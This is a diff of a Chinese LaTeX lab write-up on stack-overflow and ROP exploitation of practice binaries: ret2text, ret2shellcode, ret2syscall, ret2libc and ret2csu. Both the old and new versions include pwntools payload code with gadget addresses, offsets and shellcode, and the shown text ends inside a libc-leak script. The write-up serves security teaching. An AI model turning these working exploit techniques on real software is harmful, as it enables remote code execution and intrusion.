@@ -2,21 +2,17 @@
 \documentclass[12pt,hyperref,a4paper,UTF8]{ctexart}
 \usepackage{UCASReport}
 
-% 表格、代码与图片排版所需的宏包
 \usepackage{booktabs}
 \usepackage{tabularx}
 \usepackage{array}
-\usepackage{longtable}
 \usepackage{float}
 \usepackage{listings}
 \usepackage{xcolor}
 
 \setlength{\parindent}{2em}
 \setlength{\parskip}{0.35em}
-\setlength{\emergencystretch}{2em}
 \renewcommand{\arraystretch}{1.15}
-\setlength{\LTleft}{0pt}
-\setlength{\LTright}{0pt}
+\setlength{\emergencystretch}{2em}
 
 \definecolor{codebg}{RGB}{246,248,250}
 \definecolor{codeframe}{RGB}{210,217,225}
@@ -36,9 +32,7 @@
     columns=fullflexible,
     keepspaces=true,
     showstringspaces=false,
-    xleftmargin=1.5em,
-    aboveskip=0.6em,
-    belowskip=0.6em
+    xleftmargin=1.5em
 }
 \lstdefinestyle{plaincode}{
     basicstyle=\ttfamily\footnotesize,
@@ -49,11 +43,8 @@
     columns=fullflexible,
     keepspaces=true,
     showstringspaces=false,
-    xleftmargin=1.5em,
-    aboveskip=0.6em,
-    belowskip=0.6em
+    xleftmargin=1.5em
 }
-
 \newcommand{\code}[1]{\texttt{#1}}
 
 \begin{document}
@@ -63,678 +54,500 @@
 \newpage
 
 \begin{abstract}
-本实验围绕 Linux x86 栈溢出与 ROP（Return-Oriented Programming）展开，完成了课堂讲授的
-ret2text、ret2shellcode、ret2syscall、ret2libc1、ret2libc2、ret2libc3 六道例题，并额外完成了
-CTF-wiki 中级 ROP 中的 ret2csu。七道题均从 checksec、反汇编与调试、偏移计算开始，使用 pwntools
-编写 exploit，最终在本机实际弹出 shell 并执行 \code{id} 验证。
+本报告完成实验 2A。第一部分对课堂前四个实验 ret2text、ret2syscall、ret2libc1、ret2libc2 做精简
+复现，重点记录保护检查、IDA 反汇编、栈偏移、gadget 地址、payload 和成功 shell；第二部分对
+CTF-wiki 中级 ROP 中的 ret2csu 做完整分析，说明 64 位 csu gadget 的寄存器搬运、三阶段 payload、
+libc 泄露和 execve 调用，篇幅超过 4 页。
 
-实验环境为 Windows 11 + WSL2 Ubuntu 24.04，Linux 内核 6.18，glibc 2.39，GCC 13.3，pwntools 4.12；
-32 位题目使用 \code{gcc -m32} 编译，ret2csu 使用 64 位程序。课程讲解 PDF 未随附原始课堂二进制，
-因此本实验依据幻灯片中的漏洞模式重建了等价靶程序，所有 C 源码、汇编 gadget、编译脚本、exploit、
-日志和截图均在源码目录中，结果可重复。
+前四个实验在 Kali Linux 虚拟机中完成，使用 GEF、IDA Pro、pwntools、checksec、ROPgadget 等工具；ret2csu 在同一套 \code{level5} 和 exploit 上用本地 libc 复核。
+报告中的终端、IDA 和 GEF 截图均为实际实验过程截图；ret2csu 的 checksec、gadget 和成功结果
+截图取自本地 \code{level5} 二进制与 \code{exp\_ret2csu.py} 的真实运行输出。
 
 \vspace{0.5em}
-\noindent\textbf{关键词：}栈溢出；ROP；ret2libc；ret2csu；pwntools；NX；ASLR；PLT/GOT
+\noindent\textbf{关键词：}栈溢出；ROP；ret2text；ret2syscall；ret2libc；ret2csu；pwntools；GEF
 \end{abstract}
 
 \newpage
+\setcounter{tocdepth}{1}
 \tableofcontents
 \newpage
 
-\section{实验概述与完成情况}
+\part{前四个实验 Writeup}
 
-\subsection{实验要求}
-实验 2A 要求完成给定 ROP 攻击并写出 Writeup：复现课堂上讲授的 4--5 种 ROP 利用；再从 CTF-wiki
-的中级或高级 ROP 中任选一题，写出正文不少于 4 页的报告。本实验选择把课堂六道题全部复现，并选择
-中级 ROP 的 ret2csu 作为拓展题，因此实际完成了 7 道题。
+\section{实验概述}
 
-\subsection{完成情况}
+\subsection{完成内容}
+本部分按课程幻灯片中的四个基础 ROP 场景进行复现：
+
 \begin{table}[H]
 \centering
 \small
-\begin{tabularx}{\textwidth}{@{}p{0.8cm} p{2.8cm} p{2.2cm} >{\raggedright\arraybackslash}X p{1.2cm}@{}}
+\begin{tabularx}{\textwidth}{@{}p{0.8cm} p{3.0cm} >{\raggedright\arraybackslash}X p{1.6cm}@{}}
 \toprule
-\textbf{序号} & \textbf{题目} & \textbf{类型} & \textbf{关键机制} & \textbf{结果} \\
+\textbf{序号} & \textbf{实验} & \textbf{核心方法} & \textbf{结果} \\
 \midrule
-1 & ret2text & 课堂例题 & 覆盖返回地址到已有后门函数 & shell \\
-2 & ret2shellcode & 课堂例题 & 固定 RWX 映射 + 注入 shellcode & shell \\
-3 & ret2syscall & 课堂例题 & int 0x80 + execve 系统调用 & shell \\
-4 & ret2libc1 & 课堂例题 & system@plt + 内置 /bin/sh & shell \\
-5 & ret2libc2 & 课堂例题 & gets 写入 /bin/sh + system@plt & shell \\
-6 & ret2libc3 & 课堂例题 & write 泄露 libc + 二次 ROP & shell \\
-7 & ret2csu & CTF-wiki 中级 & csu gadget 设置 rdi/rsi/rdx & shell \\
+1 & ret2text & 覆盖返回地址到程序已有的 \code{secure()} 代码段 & shell \\
+2 & ret2syscall & ROP 设置 \code{eax/ebx/ecx/edx}，执行 \code{int 0x80} & shell \\
+3 & ret2libc1 & \code{system@plt} + 二进制内 \texttt{/bin/sh} & shell \\
+4 & ret2libc2 & \code{gets} 写入 \code{buf2}，再调用 \code{system@plt} & shell \\
 \bottomrule
 \end{tabularx}
-\caption{七道题的完成情况}
-\label{tab:done}
+\caption{第一部分完成情况}
+\label{tab:part1}
 \end{table}
 
-\begin{sloppypar}
-七道题全部通过。每个 exploit 运行后都在 shell 中执行
-\code{echo \_\_PWNED\_\_; id; exit}，用 \code{\_\_PWNED\_\_} 和
-\code{uid=1000(usr01)} 作为成功证据；逐题日志见源码目录
-\texttt{artifacts/exp\_*.log}。
-\end{sloppypar}
+四个程序均为 32 位 i386，非 PIE、无 Canary，除 ret2syscall 的静态 \code{rop} 外均开启 NX；
+ret2text 利用代码段复用，ret2syscall 直接发系统调用，ret2libc1/2 利用 PLT 调用 libc 函数。
+所有 payload 均由 pwntools 发送，成功后在 shell 中执行 \code{ls} 或 \code{whoami/id} 验证。
 
-\subsection{源码与目录}
-源码目录组织如下：
+\subsection{环境与工具}
+实验环境为 Kali Linux 虚拟机（主机名 192，用户 \code{lby}），工作目录为
+\code{~/Desktop/bin2}，该目录通过 VMware 共享目录映射到 Windows 的
+\code{E:\textbackslash gongxiang\textbackslash bin2}。使用的主要工具：
+
 \begin{itemize}
-    \item \texttt{src/}：7 个靶程序的 C 源码和 2 个汇编 gadget 文件；
-    \item \texttt{bin/}：编译后的 ELF，包含 6 个 i386 程序和 1 个 amd64 程序；
-    \item \texttt{exp/}：pwntools exploit、\texttt{common.py} 和 \texttt{run\_all.py}；
-    \item \texttt{lib32/}、\texttt{lib64/}：与运行环境一致的 libc 副本；
-    \item \texttt{artifacts/}：checksec、环境信息、运行日志和终端截图；
-    \item \texttt{report/}：本报告的 LaTeX 源码、模板和图片；
-    \item \texttt{build.sh}：一键编译并复制 libc。
+    \item \textbf{IDA Pro}：反编译 \code{main}/\code{secure}，查看函数、字符串、PLT 和交叉引用；
+    \item \textbf{GEF}：在 gdb 中查看寄存器、栈、checksec 和断点；
+    \item \textbf{pwntools}：\code{process}、\code{p32/p64}、\code{flat}、\code{ELF}；
+    \item \textbf{checksec / ROPgadget}：检查保护、搜索 \code{pop} 和 \code{int 0x80} gadget。
 \end{itemize}
-
-课程说明无需 README，因此构建、运行和 Git 说明统一放在附录 A。
-
-\subsection{关于靶程序的说明}
-工作区中只有《实验 2 讲解 2026.pdf》，没有课堂原始 ELF 或实验附件。为了完成可验证的复现，
-本实验按幻灯片中 ret2text、ret2shellcode、ret2syscall、ret2libc1--3 的漏洞模式重建了等价靶程序：
-32 位、非 PIE、无 Canary、NX 按题目需要开启或关闭，使用 \code{gets} 制造栈溢出。
-
-ret2csu 需要 64 位 \verb|__libc_csu_init| 风格的 gadget。Ubuntu 24.04 的 GCC 13 已不再为普通
-可执行文件生成该函数，因此靶程序在 \texttt{src/csu.S} 中显式提供了与经典 csu gadget 等价的指令
-序列，并在 \texttt{build.sh} 中与 C 源码一起链接。这不是额外“伪造”一个 \code{pop rdx}，而是把
-经典 csu gadget 的语义原样放入目标二进制；如果使用旧版 GCC 生成的真实
-\verb|__libc_csu_init|，地址不同，但两段结构和利用方法相同。
-
-如果更换为课程原始二进制，保护机制和偏移会变化，但分析方法和 exploit 结构不变；届时只需用
-checksec、cyclic 和 ROPgadget 重新确定地址。
-
-\section{背景知识与实验方法}
-
-\subsection{x86 栈帧与返回地址}
-32 位 x86 使用 cdecl 调用约定：参数从右向左压栈，\code{call} 指令把下一条指令地址压栈，被调
-函数用 \code{push ebp; mov ebp, esp} 建立帧，用 \code{leave; ret} 恢复。函数局部缓冲区位于
-\code{ebp} 之下，若 \code{gets} 不检查长度，输入可以依次覆盖局部变量、保存的 \code{ebp} 和返回
-地址，从而劫持 \code{EIP}。
-
-64 位 System V 调用约定则把前六个整型参数放入 \code{rdi}、\code{rsi}、\code{rdx}、\code{rcx}、
-\code{r8}、\code{r9}，栈溢出后要让 ROP 链设置这些寄存器，而不能像 32 位那样简单地把参数排在
-返回地址后面。
-
-\subsection{二进制保护与 checksec}
-RELRO 控制 GOT 是否可写；Canary 在返回地址前插入 cookie；NX/DEP 使数据页不可执行；PIE 随机化
-代码段基址；ASLR 随机化栈、堆、libc 等映射。ret2text、ret2syscall 和 ret2libc1/2 主要利用非 PIE
-的固定地址；ret2libc3 与 ret2csu 需要泄露 libc 基址来对抗 ASLR；ret2shellcode 则利用程序中固定
-的可执行映射。
-
-\begin{table}[H]
-\centering
-\footnotesize
-\begin{tabularx}{\textwidth}{@{}p{3.0cm} p{1.2cm} p{1.6cm} p{1.3cm} p{2.3cm} p{1.1cm}@{}}
-\toprule
-\textbf{程序} & \textbf{架构} & \textbf{RELRO} & \textbf{Canary} & \textbf{NX} & \textbf{PIE} \\
-\midrule
-ret2text & i386 & Partial & No & Enabled & No \\
-ret2shellcode & i386 & Partial & No & Disabled/RWX & No \\
-ret2syscall & i386 & Partial & No & Enabled & No \\
-ret2libc1 & i386 & Partial & No & Enabled & No \\
-ret2libc2 & i386 & Partial & No & Enabled & No \\
-ret2libc3 & i386 & Partial & No & Enabled & No \\
-ret2csu & amd64 & Partial & No & Enabled & No \\
-\bottomrule
-\end{tabularx}
-\caption{七道题的保护机制}
-\label{tab:checksec}
-\end{table}
-
-\subsection{实验方法}
-\begin{itemize}
-    \item 用 \code{pwn checksec} 记录保护；用 \code{objdump}/GDB 查看栈帧和缓冲区距离。
-    \item 用 \code{cyclic} 生成模式串，触发崩溃后根据 EIP/RIP 或返回地址槽计算偏移；同时用反汇编的
-          \code{ebp}/\code{rbp} 偏移核对。
-    \item 用 ROPgadget 和 pwntools 的 ELF/ROP 搜索 gadget、PLT、GOT 和符号地址。
-    \item 用 pwntools 编写 exp；在 shell 中执行 \code{echo \_\_PWNED\_\_; id; exit} 作为成功证据。
-    \item 对 ASLR 题目先泄露 libc 地址，再计算 \code{system} 和 \texttt{/bin/sh}；对固定映射题目直接跳转。
-\end{itemize}
-
-\subsection{偏移汇总}
-\begin{table}[H]
-\centering
-\small
-\begin{tabularx}{\textwidth}{@{}p{3.4cm} p{2.8cm} p{3.8cm} >{\raggedright\arraybackslash}X@{}}
-\toprule
-\textbf{程序} & \textbf{溢出函数} & \textbf{缓冲区起点} & \textbf{返回地址偏移} \\
-\midrule
-ret2text & vuln & ebp-0x48 & 76 (0x4c) \\
-ret2shellcode & vuln & ebp-0x48 & 76 (0x4c) \\
-ret2syscall & vuln & ebp-0x48 & 76 (0x4c) \\
-ret2libc1 & vuln & ebp-0x48 & 76 (0x4c) \\
-ret2libc2 & vuln & ebp-0x48 & 76 (0x4c) \\
-ret2libc3 & vuln & ebp-0x48 & 76 (0x4c) \\
-ret2csu & vuln & rbp-0x40 & 72 (0x48) \\
-\bottomrule
-\end{tabularx}
-\caption{栈溢出偏移汇总}
-\label{tab:offset}
-\end{table}
 
 \section{ret2text}
 
-\subsection{漏洞与目标}
-\begin{sloppypar}
-ret2text 的二进制中已经存在后门函数 \code{backdoor()}，它直接调用
-\code{system("/bin/sh")}。程序在 \code{vuln()} 中调用 \code{gets} 读取 64 字节缓冲区，未做长度
-检查；\code{main()} 只是打印提示并调用 \code{vuln()}。因此不需要注入代码，只需覆盖
-\code{vuln} 的返回地址为 \code{backdoor} 的地址。
-\end{sloppypar}
-
-\begin{table}[H]
-\centering
-\begin{tabularx}{\textwidth}{@{}p{3.8cm} p{4.2cm} >{\raggedright\arraybackslash}X@{}}
-\toprule
-\textbf{符号/位置} & \textbf{值} & \textbf{说明} \\
-\midrule
-backdoor & 0x08049186 & \code{system("/bin/sh")} 后门 \\
-vuln & 0x0804919f & 存在 \code{gets} 的函数 \\
-返回地址偏移 & 76 & 缓冲区 \code{ebp-0x48} 到 \code{ebp+4} \\
-NX / PIE & Enabled / No & 代码段不可写但可执行，地址固定 \\
-\bottomrule
-\end{tabularx}
-\caption{ret2text 关键地址}
-\end{table}
-
-\subsection{利用链}
-payload 由 76 个填充字节和一个 4 字节地址组成。\code{vuln} 执行 \code{leave; ret} 时，\code{ret}
-从栈顶取出 \code{backdoor} 地址，进程跳转到后门；后门内的 \code{system} 参数是二进制中固定的
-\texttt{/bin/sh} 字符串。
-
-\begin{lstlisting}[style=pycode]
-e = ELF("bin/ret2text")
-p = process(e.path)
-p.recvuntil(b"input:")
-payload = b"A" * 76 + p32(e.symbols["backdoor"])
-p.sendline(payload)
-p.sendline(b"echo __PWNED__; id; exit")
-\end{lstlisting}
+\subsection{保护与漏洞}
+用 \code{pwn checksec ./ret2text} 检查，得到 i386、Partial RELRO、No canary、NX enabled、
+No PIE（0x8048000），如图~\ref{fig:ret2text-checksec}。IDA 反编译 \code{main} 可见
+\code{char s[100]} 和 \code{gets(s)}；\code{secure()} 中存在比较分支，比较通过后会把
+\code{"/bin/sh"} 放到 \code{system} 的参数位置。
 
 \begin{figure}[H]
 \centering
-\includegraphics[width=0.95\textwidth]{figures/01_ret2text.png}
-\caption{ret2text 执行后得到 shell 并执行 id}
-\label{fig:ret2text}
+\includegraphics[width=0.62\textwidth]{figures/ret2text_checksec.png}
+\caption{ret2text 保护检查：NX 开启、无 Canary、无 PIE}
+\label{fig:ret2text-checksec}
 \end{figure}
-
-关键点是指针宽度：32 位地址 4 字节，76 字节偏移必须精确；返回地址要按小端序写入。本程序没有
-PIE，因此 \code{backdoor} 的绝对地址固定为 0x08049186，不需要泄露。
-
-\section{ret2shellcode}
-
-\subsection{漏洞与可执行区域}
-ret2shellcode 的目标没有可直接调用的后门。为了让“把 shellcode 放进可执行区域再跳转”这一机制
-稳定可复现，靶程序在固定地址 0x13370000 用 \code{mmap} 建立一页
-\verb+PROT_READ|PROT_WRITE|PROT_EXEC+ 映射，\code{vuln} 中的 \code{gets} 把输入读入栈缓冲区，
-随后 \code{memcpy} 把前 64 字节复制到该映射。栈缓冲区仍会发生溢出，因此返回地址可以被覆盖为
-0x13370000。
-
-这等价于幻灯片中“程序中恰好存在一个 rwx 区域并把输入复制进去”的情形。固定映射不受 ASLR 影响，
-只要求 shellcode 长度不超过 64 字节，且不包含换行符。
-
-\subsection{shellcode 与利用链}
-使用 pwntools 的 \code{shellcraft.i386.linux.sh()} 生成 32 位
-\code{execve("/bin/sh", 0, 0)} shellcode，本环境长度为 44 字节；把 shellcode 放在 payload 开头，
-填充到偏移 76，再写入 0x13370000。\code{memcpy} 复制 payload 的前 64 字节，恰好覆盖整个 shellcode
-和部分填充，不影响返回地址。
-
-\begin{lstlisting}[style=pycode]
-shellcode = asm(shellcraft.i386.linux.sh())   # 44 bytes
-payload = shellcode.ljust(76, b"A") + p32(0x13370000)
-p.recvuntil(b"input shellcode:")
-p.sendline(payload)
-p.sendline(b"echo __PWNED__; id; exit")
-\end{lstlisting}
 
 \begin{figure}[H]
 \centering
-\includegraphics[width=0.95\textwidth]{figures/02_ret2shellcode.png}
-\caption{ret2shellcode 跳转到固定 RWX 映射并执行 shellcode}
-\label{fig:ret2shellcode}
+\includegraphics[width=0.90\textwidth]{figures/ret2text_ida_main.png}
+\caption{IDA 反编译 ret2text 的 main：gets(s) 与 100 字节缓冲区}
+\label{fig:ret2text-ida}
 \end{figure}
 
-本题的重点不是 ROP gadget，而是“数据段可执行”这一前提。现实中同时存在 rwx 映射和可控写入的
-情况很少，因此现代系统普遍启用 NX；ret2shellcode 主要用于理解 NX 的必要性。
+\subsection{偏移与利用}
+GEF 在 \code{gets} 处断下，用 \code{p \$ebp - *(int*)\$esp} 得到缓冲区到保存 \code{ebp} 的距离
+为 \code{0x6c}（108），因此返回地址偏移为 \code{0x6c + 4 = 112}。\code{secure} 的地址为
+0x080485FD，选择 0x0804863A 作为跳转目标：该位置正好执行
+\code{mov dword ptr [esp], offset command} 并调用 \code{system}，绕过了前面的比较分支。
+
+\begin{figure}[H]
+\centering
+\includegraphics[width=0.78\textwidth]{figures/ret2text_secure.png}
+\caption{secure() 反汇编：0x0804863A 处的 system("/bin/sh") 代码路径}
+\label{fig:ret2text-secure}
+\end{figure}
+
+\begin{figure}[H]
+\centering
+\includegraphics[width=0.78\textwidth]{figures/ret2text_offset.png}
+\caption{GEF 查看 ret2text 的栈帧与返回地址距离}
+\label{fig:ret2text-offset}
+\end{figure}
+
+payload 为 112 字节填充加 4 字节目标地址：
+
+\begin{lstlisting}[style=pycode]
+sh = process('./ret2text')
+target = 0x804863a
+sh.sendline(b'A' * (0x6c + 4) + p32(target))
+sh.interactive()
+\end{lstlisting}
+
+运行 \code{python exp\_ret2text.py} 后执行 \code{ls}，成功进入 shell，如图~\ref{fig:ret2text-success}。
+
+\begin{figure}[H]
+\centering
+\includegraphics[width=0.95\textwidth]{figures/ret2text_success.png}
+\caption{ret2text 成功：返回 secure 的 system("/bin/sh") 路径并执行 ls}
+\label{fig:ret2text-success}
+\end{figure}
 
 \section{ret2syscall}
 
-\subsection{没有 system 时直接发系统调用}
-ret2syscall 的二进制没有 \code{system} 函数，但数据段里有 \texttt{/bin/sh} 字符串。32 位 Linux 的
-\code{execve} 系统调用号为 11，调用约定是 \code{eax=11}、\code{ebx=指向 /bin/sh 的指针}、
-\code{ecx=0}、\code{edx=0}，然后执行 \code{int 0x80}。因此需要用 ROP gadget 依次设置这四个
-寄存器。
+\subsection{保护与漏洞}
+目标程序为静态链接的 32 位 \code{rop}。GEF 的 \code{checksec} 显示 Canary 为 \code{x}、NX 为
+\code{v}、PIE 为 \code{x}、RELRO 为 Partial，如图~\ref{fig:syscall-checksec}。IDA 中
+\code{main} 直接调用 \code{gets}，缓冲区到返回地址的偏移由 GEF 的
+\code{p \$ebp - *(int*)\$esp} 得到 \code{0x6c}，payload 使用 \code{0x6c + 4 = 112} 字节填充。
+
+\begin{figure}[H]
+\centering
+\includegraphics[width=0.66\textwidth]{figures/syscall_checksec.png}
+\caption{ret2syscall 目标 rop 的保护检查}
+\label{fig:syscall-checksec}
+\end{figure}
+
+\begin{figure}[H]
+\centering
+\includegraphics[width=0.82\textwidth]{figures/syscall_gets.png}
+\caption{ret2syscall 的 main：gets 造成栈溢出}
+\label{fig:syscall-gets}
+\end{figure}
+
+\subsection{gadget 与利用链}
+程序中没有 \code{system}，但静态链接的 \code{rop} 中保留了系统调用所需 gadget。用 ROPgadget
+和 IDA 查找得到：
 
 \begin{table}[H]
 \centering
-\begin{tabularx}{\textwidth}{@{}p{4.2cm} p{4.0cm} >{\raggedright\arraybackslash}X@{}}
+\begin{tabularx}{\textwidth}{@{}p{5.2cm} p{4.0cm} >{\raggedright\arraybackslash}X@{}}
 \toprule
-\textbf{gadget} & \textbf{地址} & \textbf{作用} \\
+\textbf{gadget/地址} & \textbf{值} & \textbf{作用} \\
 \midrule
-\code{pop eax; ret} & 0x08049190 & 设置系统调用号 11 \\
-\code{pop ebx; ret} & 0x08049192 & 设置 \texttt{/bin/sh} 指针 \\
-\code{pop ecx; ret} & 0x08049194 & 设置 argv=0 \\
-\code{pop edx; ret} & 0x08049196 & 设置 envp=0 \\
-\code{int 0x80; ret} & 0x08049198 & 进入内核 \\
-\code{binsh} & 0x0804c010 & 固定字符串 \texttt{/bin/sh} \\
+\code{pop eax; ret} & 0x080bb196 & 系统调用号 11（execve） \\
+\code{pop edx; pop ecx; pop ebx; ret} & 0x0806eb90 & 依次设置 edx、ecx、ebx \\
+\code{int 0x80} & 0x08049421 & 触发系统调用 \\
+\code{/bin/sh} 字符串 & 0x080be408 & execve 的第一个参数 \\
 \bottomrule
 \end{tabularx}
-\caption{ret2syscall 的 gadget 与地址}
+\caption{ret2syscall 关键 gadget}
 \end{table}
 
-\subsection{利用链}
+ROP 链按 \code{pop eax -> 0xb -> pop edx/ecx/ebx -> 0/0/binsh -> int 0x80} 组织；由于
+\code{pop edx; pop ecx; pop ebx} 一次弹出三个值，顺序必须严格对应。payload：
+
 \begin{lstlisting}[style=pycode]
-payload  = b"A" * 76
-payload += p32(pop_eax) + p32(11)
-payload += p32(pop_ebx) + p32(binsh)
-payload += p32(pop_ecx) + p32(0)
-payload += p32(pop_edx) + p32(0)
-payload += p32(int80)
+pop_eax_ret = 0x080bb196
+pop_edx_ecx_ebx_ret = 0x0806eb90
+int_0x80 = 0x08049421
+binsh = 0x80be408
+payload = flat(
+    ['A' * 112, pop_eax_ret, 0xb, pop_edx_ecx_ebx_ret, 0, 0, binsh, int_0x80])
+sh.sendline(payload)
 \end{lstlisting}
 
 \begin{figure}[H]
 \centering
-\includegraphics[width=0.95\textwidth]{figures/03_ret2syscall.png}
-\caption{ret2syscall 执行 execve 后得到 shell}
-\label{fig:ret2syscall}
+\includegraphics[width=0.75\textwidth]{figures/syscall_offset.png}
+\caption{GEF 确认 rop 的栈偏移为 0x6c}
+\label{fig:syscall-offset}
 \end{figure}
 
-执行 \code{execve} 成功后进程映像被 \texttt{/bin/sh} 替换，ROP 链后续的 \code{ret} 不再执行；若
-系统调用失败，\code{int 0x80} 后的 \code{ret} 会继续使用栈上的数据，通常会崩溃。本题说明 ROP
-不仅能调用库函数，也能直接调用内核接口。
+\begin{figure}[H]
+\centering
+\includegraphics[width=0.55\textwidth]{figures/syscall_gadget.png}
+\caption{ROPgadget 找到 int 0x80（0x08049421）和 /bin/sh（0x080be408）}
+\label{fig:syscall-gadget}
+\end{figure}
+
+执行 \code{python exp\_ret2syscall.py}，shell 中 \code{ls}、\code{whoami} 成功，结果如图~\ref{fig:syscall-success}。
+
+\begin{figure}[H]
+\centering
+\includegraphics[width=0.95\textwidth]{figures/syscall_success.png}
+\caption{ret2syscall 成功：execve("/bin/sh",0,0) 后执行 ls/whoami}
+\label{fig:syscall-success}
+\end{figure}
 
 \section{ret2libc1}
 
-\subsection{利用 libc 中的 system}
-ret2libc1 的二进制中没有直接执行 \code{system} 的后门，但通过一个保留的 helper 调用导入了
-\code{system@plt}，并且数据段中存在 \texttt{/bin/sh}。32 位 cdecl 下，\code{system} 的参数直接
-排在返回地址之后，所以可以把 \code{system@plt} 地址写到返回地址槽，再依次放一个伪返回地址和
-\texttt{/bin/sh} 地址。
+\subsection{利用思路}
+ret2libc1 的二进制中存在 \texttt{/bin/sh} 字符串，且导入了 \code{system@plt}，因此不需要泄露
+libc 基址。32 位 cdecl 下参数直接排在返回地址之后，payload 结构为：
 
-\begin{table}[H]
-\centering
-\begin{tabularx}{\textwidth}{@{}p{3.8cm} p{4.0cm} >{\raggedright\arraybackslash}X@{}}
-\toprule
-\textbf{符号} & \textbf{地址} & \textbf{说明} \\
-\midrule
-\code{system@plt} & 0x08049050 & PLT 跳转到 libc \code{system} \\
-\code{binsh} & 0x0804c014 & 数据段中的 \texttt{/bin/sh} \\
-偏移 & 76 & \code{vuln} 缓冲区到返回地址 \\
-\bottomrule
-\end{tabularx}
-\caption{ret2libc1 关键地址}
-\end{table}
+\[
+\underbrace{\text{112 字节填充}}_{\text{覆盖到返回地址}}
+\;+\; \code{system@plt} \;+\; \text{4 字节伪返回地址} \;+\; \code{binsh}
+\]
+
+关键地址：\code{binsh = 0x8048720}，\code{system@plt = 0x08048460}。payload：
 
 \begin{lstlisting}[style=pycode]
-payload  = b"A" * 76
-payload += p32(e.plt["system"]) + p32(0xDEADBEEF) + p32(e.symbols["binsh"])
-p.sendline(payload)
+binsh_addr = 0x8048720
+system_plt = 0x08048460
+payload = flat([b'a' * 112, system_plt, b'b' * 4, binsh_addr])
+sh.sendline(payload)
 \end{lstlisting}
+
+执行 \code{python exp\_ret2libc1.py} 后进入 shell，执行 \code{ls} 成功，如图~\ref{fig:libc1-success}。
 
 \begin{figure}[H]
 \centering
-\includegraphics[width=0.95\textwidth]{figures/04_ret2libc1.png}
-\caption{ret2libc1 调用 system@plt 得到 shell}
-\label{fig:ret2libc1}
+\includegraphics[width=0.80\textwidth]{figures/libc1_success.png}
+\caption{ret2libc1 成功：system@plt 执行 /bin/sh}
+\label{fig:libc1-success}
 \end{figure}
-
-伪返回地址 0xDEADBEEF 只是 \code{system} 返回后的占位；实际拿到 shell 后不会正常返回。本题
-不需要 libc 基址，因为 \code{system} 通过 PLT 调用，而 \texttt{/bin/sh} 在非 PIE 二进制中地址固定。
 
 \section{ret2libc2}
 
-\subsection{没有 /bin/sh 时先写入}
-ret2libc2 删除了二进制中的 \texttt{/bin/sh} 字符串，但仍保留了 \code{gets@plt} 和
-\code{system@plt}。因此需要先用 \code{gets} 把 \texttt{/bin/sh} 写进可写的 \code{.bss}，再调用
-\code{system}。由于 \code{gets} 返回后栈顶是它的参数，需要借助一个 \code{pop ebx; ret} gadget
-把参数弹出，才能把执行流交给 \code{system}。
+\subsection{利用思路}
+ret2libc2 删除了二进制中的 \texttt{/bin/sh}，但仍保留 \code{gets@plt} 和 \code{system@plt}。
+先用 \code{gets} 把 \texttt{/bin/sh} 写入可写地址 \code{buf2}，再用 \code{pop ebx} 清理参数，
+最后调用 \code{system(buf2)}。关键地址：\code{gets@plt = 0x08048460}，
+\code{system@plt = 0x08048490}，\code{pop ebx = 0x0804843d}，\code{buf2 = 0x804a080}。
 
-\begin{table}[H]
-\centering
-\begin{tabularx}{\textwidth}{@{}p{4.2cm} p{3.8cm} >{\raggedright\arraybackslash}X@{}}
-\toprule
-\textbf{符号/gadget} & \textbf{地址} & \textbf{作用} \\
-\midrule
-\code{gets@plt} & 0x08049040 & 向 bss 写入 \texttt{/bin/sh} \\
-\code{pop ebx; ret} & 0x0804901e & 清理 \code{gets} 的参数并返回 \\
-\code{system@plt} & 0x08049050 & 执行 \code{system} \\
-\code{bss} & 0x0804c040 & 可写目标缓冲区 \\
-\bottomrule
-\end{tabularx}
-\caption{ret2libc2 关键地址}
-\end{table}
+payload：
 
-\subsection{两段式调用链}
 \begin{lstlisting}[style=pycode]
-payload  = b"A" * 76
-payload += p32(e.plt["gets"]) + p32(pop_ebx) + p32(bss)
-payload += p32(e.plt["system"]) + p32(0xDEADBEEF) + p32(bss)
-p.sendline(payload)
-p.sendline(b"/bin/sh")
+gets_plt = 0x08048460
+system_plt = 0x08048490
+pop_ebx = 0x0804843d
+buf2 = 0x804a080
+payload = flat(
+    [b'a' * 112, gets_plt, pop_ebx, buf2, system_plt, 0xdeadbeef, buf2])
+sh.sendline(payload)
+sh.sendline(b'/bin/sh')
 \end{lstlisting}
 
-执行顺序：\code{vuln} 返回 \code{gets}；\code{gets} 把下一行 \texttt{/bin/sh} 写到 bss；
-\code{gets} 返回到 \code{pop ebx}；\code{pop ebx} 弹出 bss 参数；\code{ret} 进入
-\code{system}；\code{system} 的返回地址是 0xDEADBEEF，参数是 bss。这体现了 32 位 ROP 中
-“用 gadget 清理 cdecl 参数”的常见技巧。
+执行 \code{python exp\_ret2libc2.py} 后进入 shell，结果如图~\ref{fig:libc2-success}。
 
 \begin{figure}[H]
 \centering
-\includegraphics[width=0.95\textwidth]{figures/05_ret2libc2.png}
-\caption{ret2libc2 先 gets 写入 /bin/sh 再调用 system}
-\label{fig:ret2libc2}
+\includegraphics[width=0.80\textwidth]{figures/libc2_success.png}
+\caption{ret2libc2 成功：gets 写入 /bin/sh 后调用 system}
+\label{fig:libc2-success}
 \end{figure}
 
-\section{ret2libc3}
+\part{ret2csu 报告}
 
-\subsection{泄露 libc 基址}
-ret2libc3 既没有 \code{system}，也没有 \texttt{/bin/sh}；并且 ASLR 会随机化 libc 基址。程序导入了
-\code{write} 和 \code{gets}，因此第一段 ROP 可以调用 \code{write(1, write@got, 4)}，把
-\code{write} 在 libc 中的真实地址输出到 stdout；随后返回到 \code{main}，重新触发 \code{vuln}，
-准备第二段。
+\section{ret2csu 题目分析}
 
-\begin{table}[H]
-\centering
-\small
-\begin{tabularx}{\textwidth}{@{}p{3.6cm} p{3.4cm} >{\raggedright\arraybackslash}X@{}}
-\toprule
-\textbf{项目} & \textbf{地址/偏移} & \textbf{说明} \\
-\midrule
-\code{write@plt} & 0x08049060 & 泄露函数 \\
-\code{write@got} & 0x0804c00c & 保存 \code{write} 的真实地址 \\
-\code{main} & 0x080491bb & 第一阶段返回点 \\
-\code{gets@plt} & 0x08049050 & 第二阶段写入 \texttt{/bin/sh} \\
-libc \code{write} 偏移 & 0x113a30 & Ubuntu glibc 2.39 i386 \\
-libc \code{system} 偏移 & 0x4f8d0 & Ubuntu glibc 2.39 i386 \\
-\bottomrule
-\end{tabularx}
-\caption{ret2libc3 关键地址与 libc 偏移}
-\end{table}
-
-\subsection{两阶段 exploit}
-\begin{lstlisting}[style=pycode]
-stage1  = b"A" * 76
-stage1 += p32(e.plt["write"]) + p32(e.symbols["main"])
-stage1 += p32(1) + p32(e.got["write"]) + p32(4)
-p.sendline(stage1)
-leak = p.recvn(4)
-base = u32(leak) - libc.symbols["write"]
